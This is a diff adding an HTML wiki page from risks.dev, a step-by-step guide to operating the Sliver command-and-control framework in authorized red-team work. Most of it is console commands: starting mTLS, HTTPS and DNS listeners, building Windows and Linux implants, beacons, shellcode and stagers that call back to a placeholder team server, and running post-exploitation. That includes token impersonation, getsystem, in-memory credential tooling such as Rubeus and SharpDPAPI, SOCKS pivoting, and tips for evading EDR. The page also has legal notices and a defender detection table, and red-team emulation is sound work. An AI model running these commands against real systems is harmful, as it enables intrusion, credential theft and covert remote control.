@@ -1,0 +1,333 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Operating Sliver C2 | risks.dev</title>
+<meta name="description" content="Stand up a Sliver C2 server and mTLS listeners, generate cross-platform implants and beacons, and run post-exploitation, pivoting, and BOF/.NET tooling...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/operating-sliver-c2">
+<meta property="og:title" content="Operating Sliver C2 | risks.dev">
+<meta property="og:description" content="Stand up a Sliver C2 server and mTLS listeners, generate cross-platform implants and beacons, and run post-exploitation, pivoting, and BOF/.NET tooling...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/operating-sliver-c2">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/red-teaming">Red teaming</a></nav>
+<h1>Operating Sliver C2</h1>
+<p class="lead">Stand up a Sliver C2 server and mTLS listeners, generate cross-platform implants and beacons, and run post-exploitation, pivoting, and BOF/.NET tooling via the Armory for adversary emulation. Use during authorized, rules-of-engagement-bound red-team engagements that need a full open-source C2 lifecycle spanning server setup, implant generation, and post-exploitation tradecraft.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-opsec-and-detection-considerations">OPSEC and Detection Considerations</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 19, 2026: installs now use fixed versions and check downloads before running them.</p>
+</blockquote>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing, red-team engagements, and educational purposes only. Operating a command-and-control framework against systems you do not own or lack explicit written authorization to test is illegal and may violate computer fraud, wiretap, and abuse statutes. Always work within a signed rules-of-engagement document.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>Sliver is an open-source, cross-platform adversary emulation and command-and-control (C2) framework developed by BishopFox (<a href="https://github.com/BishopFox/sliver" rel="nofollow noopener">https://github.com/BishopFox/sliver</a>). It is written in Go and is widely used by red teams as a modern, open alternative to commercial frameworks such as Cobalt Strike. Sliver supports two implant interaction models: <strong>sessions</strong> (interactive, real-time) and <strong>beacons</strong> (asynchronous check-in with configurable jitter), and it speaks C2 over Mutual TLS (mTLS), WireGuard, HTTP(S), and DNS. Each implant is dynamically compiled with per-binary, asymmetric encryption keys, so no two implants share static signatures.</p>
+<p>Sliver also ships an <strong>armory</strong> — an alias and extension package manager that installs third-party tooling such as Beacon Object Files (BOFs) and .NET assemblies (e.g., <code>sharpdpapi</code>, <code>seatbelt</code>, <code>rubeus</code>) for in-memory execution. Because Sliver has been adopted by real threat actors (documented by Cybereason, Microsoft, and others), exercising it during sanctioned engagements is valuable both for emulating realistic adversary tradecraft and for validating that defensive controls (EDR, network detection, DNS monitoring) catch its C2 channels. This skill covers deploying the server, generating implants, managing listeners, running post-exploitation, and pivoting through compromised hosts.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When conducting an authorized red-team engagement that requires a resilient, multi-protocol C2 channel</li>
+<li>When emulating a specific threat actor&#39;s TTPs that include Sliver (per CTI reporting) during a purple-team exercise</li>
+<li>When validating that EDR and network monitoring detect mTLS/HTTPS/DNS beaconing</li>
+<li>When demonstrating post-exploitation and lateral movement impact for a report</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>A dedicated Linux redirector/team-server host (Sliver server runs on Linux/macOS/Windows; Linux is standard)</li>
+<li>Root or sudo for binding privileged ports (443/53) and installing the multiplayer daemon</li>
+<li>Outbound/inbound network reachability matching the chosen C2 protocol</li>
+<li>Familiarity with Active Directory and post-exploitation concepts</li>
+<li>Signed authorization / rules of engagement</li>
+</ul>
+<p>Install Sliver server with the official one-liner, or download release binaries:</p>
+<pre tabindex="0"><code># Official installer: read it before running it as root. It checks the Sliver
+# files it downloads against the maker's signing key
+curl -fsSL https://sliver.sh/install -o sliver-install.sh
+less sliver-install.sh
+sudo bash sliver-install.sh
+
+# Or download a fixed release, and only use it if each SHA-256 matches
+# To use a newer release, change the version and the SHA-256 together, using the maker's release page.
+curl -fsSL -o sliver-server_linux https://github.com/BishopFox/sliver/releases/download/v1.7.9/sliver-server_linux-amd64
+curl -fsSL -o sliver-client_linux https://github.com/BishopFox/sliver/releases/download/v1.7.9/sliver-client_linux-amd64
+echo &quot;6c54ea94961f15de22bb765911b850d054e66f69069e4b799ab7cc3134e8ef36  sliver-server_linux&quot; | sha256sum -c - &amp;&amp; chmod +x sliver-server_linux
+echo &quot;9f66bd5d55ec190905688184b029032a0e8c454ff83b76c91884f65384207672  sliver-client_linux&quot; | sha256sum -c - &amp;&amp; chmod +x sliver-client_linux</code></pre>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Launch the Sliver server console and operate in single- or multiplayer mode</li>
+<li>Start mTLS, HTTPS, and DNS C2 listeners</li>
+<li>Generate session and beacon implants for multiple OS/architectures</li>
+<li>Stage implants and host them for delivery</li>
+<li>Interact with callbacks, run post-exploitation, and dump credentials</li>
+<li>Install and run armory extensions (BOFs and .NET assemblies)</li>
+<li>Pivot through a compromised host into segmented networks</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>ID</th>
+<th>Technique</th>
+<th>Use in this skill</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1071.001</td>
+<td>Application Layer Protocol: Web Protocols</td>
+<td>Sliver HTTP(S) C2 listeners blend implant traffic with normal web traffic</td>
+</tr>
+</tbody></table></div>
+<p>Related techniques exercised by the workflow:</p>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>ID</th>
+<th>Technique</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1572</td>
+<td>Protocol Tunneling (WireGuard / pivot tunnels)</td>
+</tr>
+<tr>
+<td>T1090.001</td>
+<td>Internal Proxy (Sliver pivots)</td>
+</tr>
+<tr>
+<td>T1059</td>
+<td>Command and Scripting Interpreter (implant execute-assembly / shell)</td>
+</tr>
+<tr>
+<td>T1620</td>
+<td>Reflective Code Loading (in-memory .NET execution)</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-start-the-sliver-server-console">Step 1: Start the Sliver server console</h3>
+<p>Run the server interactively to get the operator console:</p>
+<pre tabindex="0"><code>sudo ./sliver-server</code></pre>
+<p>Inside the <code>sliver &gt;</code> console, confirm version and view help:</p>
+<pre tabindex="0"><code>sliver &gt; version
+sliver &gt; help</code></pre>
+<h3 id="s-step-2-optional-configure-multiplayer-for-a-team">Step 2: (Optional) Configure multiplayer for a team</h3>
+<p>On the server, generate an operator config and start the multiplayer listener:</p>
+<pre tabindex="0"><code>sliver &gt; new-operator --name operator1 --lhost teamserver.example.com --save ./operator1.cfg
+sliver &gt; multiplayer --lport 31337</code></pre>
+<p>Distribute <code>operator1.cfg</code> to teammates, who import it with the standalone client:</p>
+<pre tabindex="0"><code>./sliver-client import ./operator1.cfg
+./sliver-client</code></pre>
+<h3 id="s-step-3-start-c2-listeners">Step 3: Start C2 listeners</h3>
+<p>Start one or more listeners. mTLS is the most robust; HTTPS blends with web traffic; DNS is the stealthiest egress for restrictive networks:</p>
+<pre tabindex="0"><code># Mutual TLS listener on 443
+sliver &gt; mtls --lport 443
+
+# HTTPS listener (serves on 443 by default; supports custom certs)
+sliver &gt; https --lport 443
+
+# Plain HTTP (useful behind a TLS-terminating redirector)
+sliver &gt; http --lport 80
+
+# DNS listener for a delegated zone you control
+sliver &gt; dns --domains c2.example.com. --lport 53
+
+# View running listeners / background jobs
+sliver &gt; jobs</code></pre>
+<h3 id="s-step-4-generate-implants">Step 4: Generate implants</h3>
+<p>Generate a session implant pointing at your mTLS endpoint:</p>
+<pre tabindex="0"><code>sliver &gt; generate --mtls teamserver.example.com:443 --os windows --arch amd64 --format exe --save /tmp/</code></pre>
+<p>Generate a <strong>beacon</strong> with jitter for asynchronous, lower-noise operation:</p>
+<pre tabindex="0"><code>sliver &gt; generate beacon --mtls teamserver.example.com:443 --os windows --arch amd64 --seconds 60 --jitter 30 --save /tmp/</code></pre>
+<p>Other useful formats and channels:</p>
+<pre tabindex="0"><code># HTTPS beacon, shellcode format for injection
+sliver &gt; generate beacon --http teamserver.example.com --os windows --arch amd64 --format shellcode --save /tmp/
+
+# DNS implant for egress-restricted targets
+sliver &gt; generate --dns c2.example.com. --os windows --format exe --save /tmp/
+
+# Linux/macOS ELF/Mach-O implants
+sliver &gt; generate --mtls teamserver.example.com:443 --os linux --arch amd64 --format elf --save /tmp/
+
+# List and remove generated implant builds
+sliver &gt; implants
+sliver &gt; implants rm IMPLANT_NAME</code></pre>
+<h3 id="s-step-5-stage-implants-optional">Step 5: Stage implants (optional)</h3>
+<p>Host a stager for size-constrained delivery. First start a stage listener, then generate a matching stager:</p>
+<pre tabindex="0"><code>sliver &gt; profiles new --mtls teamserver.example.com:443 --format shellcode --os windows --arch amd64 win-stage
+sliver &gt; stage-listener --url tcp://teamserver.example.com:8443 --profile win-stage
+sliver &gt; generate stager --lhost teamserver.example.com --lport 8443 --arch amd64 --format c</code></pre>
+<h3 id="s-step-6-interact-with-callbacks">Step 6: Interact with callbacks</h3>
+<p>When an implant calls back, list and select it:</p>
+<pre tabindex="0"><code># Interactive sessions
+sliver &gt; sessions
+sliver &gt; use SESSION_ID
+
+# Asynchronous beacons
+sliver &gt; beacons
+sliver &gt; use BEACON_ID</code></pre>
+<p>Inside an interactive session run core post-exploitation commands:</p>
+<pre tabindex="0"><code>sliver (SESSION) &gt; info
+sliver (SESSION) &gt; whoami
+sliver (SESSION) &gt; getprivs
+sliver (SESSION) &gt; ls
+sliver (SESSION) &gt; netstat
+sliver (SESSION) &gt; ps -T            # show injected/protected processes
+sliver (SESSION) &gt; screenshot
+sliver (SESSION) &gt; execute -o whoami /all</code></pre>
+<p>Get a system shell or run a command without spawning a noisy cmd.exe:</p>
+<pre tabindex="0"><code>sliver (SESSION) &gt; shell            # full interactive shell (noisy; use sparingly)
+sliver (SESSION) &gt; execute -o ipconfig /all</code></pre>
+<h3 id="s-step-7-privilege-escalation-and-credential-access">Step 7: Privilege escalation and credential access</h3>
+<pre tabindex="0"><code># Migrate into another process / impersonate
+sliver (SESSION) &gt; migrate PID
+sliver (SESSION) &gt; make-token -u DOMAIN\\user -p Password123
+sliver (SESSION) &gt; getsystem        # attempt SYSTEM via service/named-pipe
+
+# Run .NET tooling in memory (after armory install, see Step 8)
+sliver (SESSION) &gt; rubeus triage
+sliver (SESSION) &gt; seatbelt -group=system</code></pre>
+<h3 id="s-step-8-install-and-run-armory-extensions">Step 8: Install and run armory extensions</h3>
+<p>The armory installs BOFs and .NET assemblies for in-memory use:</p>
+<pre tabindex="0"><code>sliver &gt; armory                     # list available packages
+sliver &gt; armory install all         # or: armory install rubeus / sharpdpapi / etc.
+sliver &gt; armory update</code></pre>
+<p>Once installed, the alias/extension is available inside a session as a first-class command:</p>
+<pre tabindex="0"><code>sliver (SESSION) &gt; sharp-dpapi triage
+sliver (SESSION) &gt; sa-whoami        # SA = situational awareness BOFs
+sliver (SESSION) &gt; inline-execute-assembly /opt/tools/Seatbelt.exe -group=all</code></pre>
+<h3 id="s-step-9-pivot-into-segmented-networks">Step 9: Pivot into segmented networks</h3>
+<p>Sliver supports named-pipe and TCP pivots plus SOCKS/port-forwarding for tooling:</p>
+<pre tabindex="0"><code># Start a SOCKS5 proxy over the implant for proxychains-driven tools
+sliver (SESSION) &gt; socks5 start --port 1081
+
+# Local/reverse port forwards
+sliver (SESSION) &gt; portfwd add --bind 127.0.0.1:3389 --remote 10.0.5.20:3389
+
+# TCP pivot listener on the beachhead so deeper implants chain through it
+sliver (SESSION) &gt; pivots tcp --bind 0.0.0.0:9898
+sliver &gt; generate --tcp-pivot 10.0.5.10:9898 --os windows --format exe --save /tmp/
+sliver (SESSION) &gt; pivots                # list active pivot graph</code></pre>
+<h3 id="s-step-10-clean-up">Step 10: Clean up</h3>
+<p>Remove implants, close sessions, and stop listeners at engagement end:</p>
+<pre tabindex="0"><code>sliver (SESSION) &gt; kill              # terminate the implant cleanly
+sliver &gt; jobs -k JOB_ID             # stop a specific listener
+sliver &gt; implants rm IMPLANT_NAME</code></pre>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Resource</th>
+<th>Purpose</th>
+<th>Link</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Sliver (BishopFox)</td>
+<td>C2 framework source and releases</td>
+<td><a href="https://github.com/BishopFox/sliver" rel="nofollow noopener">https://github.com/BishopFox/sliver</a></td>
+</tr>
+<tr>
+<td>Sliver Wiki</td>
+<td>Official documentation</td>
+<td><a href="https://github.com/BishopFox/sliver/wiki" rel="nofollow noopener">https://github.com/BishopFox/sliver/wiki</a></td>
+</tr>
+<tr>
+<td>Sliver docs site</td>
+<td>Migrated docs</td>
+<td><a href="https://sliver.sh/docs" rel="nofollow noopener">https://sliver.sh/docs</a></td>
+</tr>
+<tr>
+<td>Sliver Armory</td>
+<td>Extension/alias package index</td>
+<td><a href="https://github.com/sliverarmory" rel="nofollow noopener">https://github.com/sliverarmory</a></td>
+</tr>
+<tr>
+<td>MITRE ATT&amp;CK T1071.001</td>
+<td>Web Protocols technique</td>
+<td><a href="https://attack.mitre.org/techniques/T1071/001/" rel="nofollow noopener">https://attack.mitre.org/techniques/T1071/001/</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-opsec-and-detection-considerations">OPSEC and Detection Considerations</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Channel</th>
+<th>Blends with</th>
+<th>Defender detection opportunity</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>mTLS (443)</td>
+<td>TLS traffic</td>
+<td>JA3/JA3S fingerprinting, self-signed cert anomalies</td>
+</tr>
+<tr>
+<td>HTTPS</td>
+<td>Web browsing</td>
+<td>Beaconing periodicity, URI/User-Agent profiling</td>
+</tr>
+<tr>
+<td>DNS</td>
+<td>DNS resolution</td>
+<td>High-entropy/long subdomain queries, TXT volume</td>
+</tr>
+<tr>
+<td>WireGuard</td>
+<td>VPN traffic</td>
+<td>Unexpected UDP tunnels from workstations</td>
+</tr>
+</tbody></table></div>
+<ul>
+<li>Prefer <strong>beacons with jitter</strong> over interactive sessions to reduce timing regularity.</li>
+<li>Avoid <code>shell</code> — it spawns <code>cmd.exe</code>/<code>powershell.exe</code> children that EDR flags; prefer <code>execute</code> and inline assemblies.</li>
+<li>Use redirectors (nginx/Apache) in front of HTTP(S) listeners so the team server IP is never exposed.</li>
+</ul>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> Sliver server console launches and <code>version</code> reports the installed build</li>
+<li><input disabled="" type="checkbox"> At least one listener (mTLS/HTTPS/DNS) is running and visible in <code>jobs</code></li>
+<li><input disabled="" type="checkbox"> A session implant and a beacon implant are generated for the target OS/arch</li>
+<li><input disabled="" type="checkbox"> An implant calls back and appears in <code>sessions</code>/<code>beacons</code></li>
+<li><input disabled="" type="checkbox"> Post-exploitation commands (<code>info</code>, <code>whoami</code>, <code>screenshot</code>) execute successfully</li>
+<li><input disabled="" type="checkbox"> An armory extension is installed and executed in-memory</li>
+<li><input disabled="" type="checkbox"> A SOCKS proxy or port-forward is established for pivoting</li>
+<li><input disabled="" type="checkbox"> Implants killed, listeners stopped, and artifacts removed at cleanup</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/red-teaming">Red teaming</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>operating-sliver-c2</code></li>
+<li>MITRE ATT&amp;CK: T1071.001</li>
+<li>NIST CSF: DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-sliver-bishopfox">Sliver (BishopFox)</a>, <a href="/wiki/security-tools#t-sliver-wiki">Sliver Wiki</a>, <a href="/wiki/security-tools#t-sliver-docs-site">Sliver docs site</a>, <a href="/wiki/security-tools#t-sliver-armory">Sliver Armory</a>, <a href="/wiki/security-tools#t-mitre-att-ck-t1071-001">MITRE ATT&amp;CK T1071.001</a></li>
+<li><a href="/skills/operating-sliver-c2/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/building-c2-infrastructure-with-sliver-framework">Building C2 Infrastructure with Sliver Framework</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/building-adversary-infrastructure-tracking-system">Building Adversary Infrastructure Tracking System</a></li><li><a href="/wiki/guides/implementing-mtls-for-zero-trust-services">Implementing mTLS for Zero Trust Services</a></li><li><a href="/wiki/guides/operating-havoc-c2">Operating Havoc C2</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/building-red-team-c2-infrastructure-with-havoc">Building Red Team C2 Infrastructure with Havoc</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
